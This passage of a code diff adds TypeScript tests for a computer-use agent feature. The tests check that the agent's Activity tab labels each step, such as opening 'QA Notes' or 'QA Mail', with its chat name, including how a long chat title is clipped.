+  await fixture({}, async ({ api, bridge, chat }) => {
+    const desk = desktop();
+    let mac!: Bridge, hold: (() => Promise<unknown>) | undefined;
+    mac = await bridge(ready, command => {
+      const work = command.op === "open_app" ? hold : undefined;
+      if (!work) return desk(command);
+      hold = undefined;
+      void work().then(() => mac.reply(command, desk(command) as Exclude<Reply, "close" | undefined>));
+      return undefined;
+    });
+    const model = { model: { provider: "custom", modelId: "fixture" } };
+    const main = ((await (await api("/api/conversations/main", "POST", model)).json()) as { id: number }).id;
+    let task: unknown;
+    hold = async () => { task = ((await (await api("/api/computer/agent")).json()) as { task: unknown }).task; };
+    await chat([call("open_app", { app: "QA Notes" })], { conversation: main });
+    expect(task).toEqual({ conversation: main, chat: "Main chat", mainChat: true, state: "working" });
+    await chat([call("open_app", { app: "QA Mail" })], { conversation: main });
+    const side = ((await (await api("/api/conversations", "POST", model)).json()) as { id: number }).id;
+    expect((await api(`/api/conversations/${side}`, "PATCH", { title: "Groceries" })).status).toBe(200);
+    hold = () => api(`/api/conversations/${side}`, "PATCH", { title: "Lunch with Ada" });
+    await chat([call("open_app", { app: "QA Mail" }), call("observe", { screenshot: false })], { conversation: side });
+    expect(mac.messages.filter(message => message.type === "agent" && message.on).map(({ type: _type, on: _on, ...rest }) => rest)).toEqual([
+      { chat: "Main chat", mainChat: true }, { chat: "Main chat", mainChat: true }, { chat: "Groceries" }, { chat: "Lunch with Ada" }]);
+    const activity = (await (await api("/api/computer/agent")).json()) as { actions: { conversation: number; chat: string; mainChat?: true; action: string }[] };
+    expect(activity.actions.map(({ conversation, chat, mainChat, action }) => ({ conversation, chat, mainChat, action })) as unknown).toEqual([
+      { conversation: side, chat: "Lunch with Ada", action: "observe" }, { conversation: side, chat: "Groceries", action: "open_app" },
+      { conversation: main, chat: "Main chat", mainChat: true, action: "open_app" }, { conversation: main, chat: "Main chat", mainChat: true, action: "open_app" }]);
+  });
+}, 60_000);
+
 test("Computer use UI CU-06/08/10/12/14 the turn-on row, the hand-over and paused cards and the Activity tab in the browser, in English and Chinese", async () => {
   const { chromium } = await import(Bun.resolveSync("playwright-core", join(ROOT, "apps/linux"))) as typeof import("../../../../../apps/linux/node_modules/playwright-core");
   const browser = await chromium.launch({ headless: true });
@@ -698,16 +874,26 @@ test("Computer use UI CU-06/08/10/12/14 the turn-on row, the hand-over and pause
       expect(parsed((await handing).results[2]!)).toMatchObject({ handedOff: true, app: vault });
       await page.getByTestId("resolved-desktop").waitFor();
 
-      // CU-10: the agent panel's Activity names the app and the chat for each step.
+      // CU-10: the agent panel's Activity names the app and the chat for each step: Main chat by that name, another chat by its title on one line.
+      const main = ((await (await api("/api/conversations/main", "POST", { model: { provider: "custom", modelId: "fixture" } })).json()) as { id: number }).id;
+      await chat([call("open_app", { app: "QA Notes" })], { conversation: main });
+      const long = "Plan the week: groceries, the dentist on Thursday, a birthday present for Ada and the reply about lunch on Friday";
+      expect((await api(`/api/conversations/${id}`, "PATCH", { title: long })).status).toBe(200);
       const tab = page.getByTestId("muse-agent-activity");
       if (!await tab.waitFor({ timeout: 3_000 }).then(() => true, () => false)) await page.locator('[data-testid="agent-presence-avatar"]:visible, [data-testid="muse-agent-open"]:visible').first().click();
       await page.getByTestId("muse-agent-activity").click();
       const activity = page.getByTestId("computer-activity");
       await activity.waitFor();
       expect(await page.getByTestId("computer-activity-heading").innerText()).toBe(`On ${hostName}`);
-      await activity.getByTestId("computer-action").first().filter({ hasText: "Handed to you in QA Vault" }).waitFor();
+      await activity.getByTestId("computer-action").first().filter({ hasText: "Opened QA Notes" }).waitFor();
+      await activity.getByTestId("computer-action-chat").filter({ hasText: long }).first().waitFor();
       const rows = await activity.getByTestId("computer-action").allInnerTexts();
-      expect(rows.map(text => text.split("\n")[0])).toEqual(["Handed to you in QA Vault", "Looked at QA Vault", "Opened QA Vault"]);
+      expect(rows.map(text => text.split("\n")[0])).toEqual(["Opened QA Notes", "Handed to you in QA Vault", "Looked at QA Vault", "Opened QA Vault"]);
+      const chats = activity.getByTestId("computer-action-chat");
+      expect(await chats.allInnerTexts()).toEqual(["Main chat", long, long, long]);
+      const lines = await chats.evaluateAll(elements => elements.map(element => ({ clipped: element.scrollWidth > element.clientWidth, height: element.getBoundingClientRect().height })));
+      expect(lines.map(line => line.clipped)).toEqual([false, true, true, true]);
+      expect(new Set(lines.map(line => line.height)).size).toBe(1);
       if (shots) await page.screenshot({ path: join(shots, "computer-use-activity-1280.png"), animations: "disabled" });
       await context.close();
 
